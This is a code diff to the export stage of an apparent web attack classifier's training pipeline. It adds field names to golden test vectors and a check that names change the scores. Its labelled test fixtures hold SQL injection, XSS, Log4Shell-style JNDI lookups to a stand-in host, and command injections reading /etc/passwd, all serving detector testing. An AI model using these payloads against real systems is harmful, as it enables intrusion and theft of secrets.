@@ -44,6 +44,16 @@ ever hold sources allowed for the model line. Never live traffic (C6 B9):
 the public line has none, and the private line would need this list to
 exclude it (it does: only `public_model: true` sources are taken).
 
+**Bundle format 2** (dev-docs/ml/field-aware-input.md): the model takes
+the run's layout (290 tokens, vocabulary 274), and every golden vector also
+holds `name_base64`, the field's name. For a kind with a name it is drawn
+by sha256 of the vector id from the run's name pool (names.py); a name kind
+holds its own value as its name (C5), `path` and `body_raw` an empty one.
+Fixed records cover what check 16 must see in the name code (`NAME_CASES`),
+and the stage fails if the same value under `title` and `cmd` scores the
+same, since the vectors would then not test the name at all. The slot is
+always `shrike_core`'s, through `tokens(..., name=, format=2)`.
+
 **Both architectures**: `export` runs the golden check on its own machine;
 `verify-vectors` runs it on another one with the same files and writes
 `WORK/verify/<arch>.json`. It reads only `export/` and the stage.json files
@@ -58,7 +68,7 @@ import random
 
 import numpy as np
 
-from . import bundlecheck, data, records
+from . import bundlecheck, data, names, records
 from . import model as M
 from .stage import StageError, fresh_dir, read_stage, sha256_file, write_stage
 from .train import load_weights
@@ -80,6 +90,17 @@ ATTACKS = {
     "other_attack": ["${jndi:ldap://x.example/a}", "${env:AWS_SECRET}", "{\"$where\": \"1 == 1\"}"],
 }
 CLEARED = ["alice@example.com", "en-US,en", "v1.2.3", "session_id", "12:30:00", "a-b_c.d"]
+# Format 2: (id, kind, name, label, value) of the fixed golden records of the design note.
+NAME_CASES = [
+    ("name-long", "query", b"a_parameter_name_of_exactly_forty_bytes_", "sqli", b"x' UNION SELECT password FROM users--"),
+    ("name-header-case", "header", b"X-Forwarded-For", "other_attack", b"1.2.3.4 ${jndi:ldap://x.example/a}"),
+    ("name-json-path", "json", b'a.b[0]["c.d"]', "xss", b"<script>alert(1)</script>"),
+    ("name-not-utf8", "form", b"n\xff\xfe", "cmdi", b"a; cat /etc/passwd"),
+    ("name-title", "query", b"title", "cmdi", b"x | id; uname -a"),
+    ("name-cmd", "query", b"cmd", "cmdi", b"x | id; uname -a"),
+]
+NAME_KINDS = ("query_name", "form_name", "cookie_name", "json_name", "multipart_name")
+MAX_NAME_BYTES = 1024
 
 
 def arch():
@@ -214,30 +235,57 @@ def _real_values(work, manifest, line):
     return [(c, v) for c in data.CLASSES for v in picked[c]]
 
 
-def golden_vectors(model_bytes, values, kinds, prefilter):
+def vector_name(vid, kind, value, pool):
+    """The name of a format 2 golden vector: drawn from the pool, the value itself for a name kind, else empty."""
+    if kind in NAME_KINDS:
+        return value[:MAX_NAME_BYTES]
+    return names.draw(vid, kind, pool)
+
+
+def golden_vectors(model_bytes, values, kinds, prefilter, fmt=1, pool=None):
     """vectors.jsonl records: each value at a kind (round robin), probabilities one window per call.
 
-    `prefilter`: the run's prefilter version, which the bundle records."""
+    `prefilter`: the run's prefilter version, which the bundle records. `fmt`: the bundle format; format 2
+    adds `name_base64` from `pool` and the fixed NAME_CASES records."""
     import shrike_core
 
     _runtime()
     s = bundlecheck.session(model_bytes)
     out, total, dropped = [], 0, 0
-    for n, (label, value) in enumerate(values):
-        kind = kinds[n % len(kinds)]
+    items = [(f"{label}-{n:04d}", kinds[n % len(kinds)], None, label, value) for n, (label, value) in enumerate(values)]
+    if fmt != 1:
+        items = NAME_CASES + items  # first, so the window budget never drops them
+    for n, (vid, kind, name, label, value) in enumerate(items):
         windows = []
-        for seq in shrike_core.tokens(kind, value, prefilter):
+        if fmt == 1:
+            seqs = shrike_core.tokens(kind, value, prefilter)
+        else:
+            name = vector_name(vid, kind, value, pool) if name is None else name
+            seqs = shrike_core.tokens(kind, value, prefilter, name=name, format=fmt)
+        for seq in seqs:
             p = s.run(["probabilities"], {"tokens": np.array([seq], dtype=np.int64)})[0][0]
             windows.append([float(np.format_float_positional(np.float32(x), unique=True, trim="-")) for x in p])
         if total + len(windows) > MAX_TOTAL_WINDOWS:
-            dropped = len(values) - n
+            dropped = len(items) - n
             break
         total += len(windows)
-        out.append({"id": f"{label}-{n:04d}", "kind": kind, "label": label,
-                    "value_base64": base64.b64encode(value).decode(), "windows": windows})
+        v = {"id": vid, "kind": kind, "label": label, "value_base64": base64.b64encode(value).decode(),
+             "windows": windows}
+        if fmt != 1:
+            v["name_base64"] = base64.b64encode(name).decode()
+        out.append(v)
     if dropped:
         print(f"export: {dropped} golden values left out, the set reached {MAX_TOTAL_WINDOWS} windows")
     return out
+
+
+def name_errors(vectors):
+    """Format 2: the fixed name records are all there, and the same value under two names scores differently."""
+    by_id = {v["id"]: v for v in vectors}
+    errors = [f"the fixed golden record {c[0]} is missing" for c in NAME_CASES if c[0] not in by_id]
+    if not errors and by_id["name-title"]["windows"] == by_id["name-cmd"]["windows"]:
+        errors.append("the same value scores the same under title and cmd: the vectors would not test the name")
+    return errors
 
 
 TRAIN_CHECK_TOLERANCE = 1e-4
@@ -289,13 +337,13 @@ def dump_vectors(vectors):
     return "".join(json.dumps(v, separators=(",", ":")) + "\n" for v in vectors).encode()
 
 
-def verify(model_bytes, vectors_bytes, prefilter):
-    """The golden check (C6 step 16) on this machine, with the run's prefilter version: a dict for the
-    report or the verify file."""
+def verify(model_bytes, vectors_bytes, prefilter, fmt=1):
+    """The golden check (C6 step 16) on this machine, with the run's prefilter version and bundle format: a
+    dict for the report or the verify file."""
     _runtime()
-    vectors = bundlecheck.parse_vectors(vectors_bytes)
+    vectors = bundlecheck.parse_vectors(vectors_bytes, fmt=fmt)
     try:
-        worst = bundlecheck.golden(model_bytes, vectors, prefilter_version=prefilter)
+        worst = bundlecheck.golden(model_bytes, vectors, prefilter_version=prefilter, fmt=fmt)
         ok, error = True, None
     except bundlecheck.BundleError as e:
         worst, ok, error = None, False, str(e)
@@ -307,23 +355,31 @@ def verify(model_bytes, vectors_bytes, prefilter):
 def run(manifest, work, log=print):
     import shrike_core
 
+    from . import windows  # needs shrike_core, like the rest of this function
+
     read_stage(work, "train", manifest)
     sp = read_stage(work, "split", manifest)
     width = data.sequence_length(sp)
+    lay = M.layout(sp["report"]["shrike_core"]["tokens"])
+    fmt = windows.recorded_bundle_format(sp)
+    pool = None
+    if fmt != 1:
+        read_stage(work, "extract", manifest)  # verifies the name pool file
+        pool = names.read(work / "extract" / names.FILE_NAME)
     kinds = list(shrike_core.LOCATION_KINDS)
-    weights = load_weights(work)
+    weights = load_weights(work, lay)
     n_params = M.count_parameters(weights)
     if n_params > M.MAX_PARAMETERS:
         raise StageError(f"the model has {n_params} parameters, spec 9.2 allows {M.MAX_PARAMETERS}")
-    float_bytes = M.onnx_model(weights, quantised=False).SerializeToString()
-    qmodel = M.onnx_model(weights, quantised=True)
+    float_bytes = M.onnx_model(weights, quantised=False, lay=lay).SerializeToString()
+    qmodel = M.onnx_model(weights, quantised=True, lay=lay)
     errors = M.check_quantised(qmodel)
     if errors:
         raise StageError("the exported model is not 8-bit quantised:\n" + "\n".join(errors))
     quant_bytes = qmodel.SerializeToString()
     try:
         bundlecheck.check_model_proto(quant_bytes)
-        bundlecheck.check_session_io(quant_bytes)
+        bundlecheck.check_session_io(quant_bytes, fmt)
     except bundlecheck.BundleError as e:
         raise StageError(f"the exported model would fail the engine's checks: {e}") from None
     if len(quant_bytes) > bundlecheck.MAX_FILE_BYTES[1]:
@@ -342,15 +398,13 @@ def run(manifest, work, log=print):
                          f"at most {MAX_QUANTISATION_LOSS} is allowed (spec 10.2)")
 
     values = _synthetic_values(kinds) + _real_values(work, manifest, sp["report"]["line"])
-    from . import windows  # needs shrike_core, like the rest of this function
-
     prefilter = windows.recorded_prefilter_version(sp)
-    vectors = golden_vectors(quant_bytes, values, kinds, prefilter)
-    errors = coverage_errors(vectors, kinds, prefilter)
+    vectors = golden_vectors(quant_bytes, values, kinds, prefilter, fmt, pool)
+    errors = coverage_errors(vectors, kinds, prefilter) + (name_errors(vectors) if fmt != 1 else [])
     if errors:
         raise StageError("the golden vectors do not cover what C6 requires:\n" + "\n".join(errors))
     vectors_bytes = dump_vectors(vectors)
-    local = verify(quant_bytes, vectors_bytes, prefilter)
+    local = verify(quant_bytes, vectors_bytes, prefilter, fmt)
     if not local["passed"]:
         raise StageError(f"the golden check fails on this machine ({local['arch']}): {local['error']}")
 
@@ -371,6 +425,8 @@ def run(manifest, work, log=print):
         "golden_check": local,
         "line": sp["report"]["line"],
     }
+    if fmt != 1:
+        report["bundle_format"] = fmt
     inputs = {"train/stage.json": sha256_file(work / "train" / "stage.json"),
               "split/stage.json": sha256_file(work / "split" / "stage.json")}
     write_stage(work, "export", manifest, inputs, report)
@@ -387,9 +443,10 @@ def verify_run(manifest, work):
     # split/stage.json and train/stage.json on the other machine.
     split_doc = json.loads((work / "split" / "stage.json").read_text(encoding="utf-8"))
     prefilter = windows.recorded_prefilter_version(split_doc)
+    fmt = windows.recorded_bundle_format(split_doc)
     model_bytes = (work / "export" / "model.onnx").read_bytes()
     vectors_bytes = (work / "export" / "vectors.jsonl").read_bytes()
-    result = verify(model_bytes, vectors_bytes, prefilter)
+    result = verify(model_bytes, vectors_bytes, prefilter, fmt)
     result["export_stage_sha256"] = sha256_file(work / "export" / "stage.json")
     result["model_sha256"] = doc["outputs"]["model.onnx"]
     result["vectors_sha256"] = doc["outputs"]["vectors.jsonl"]
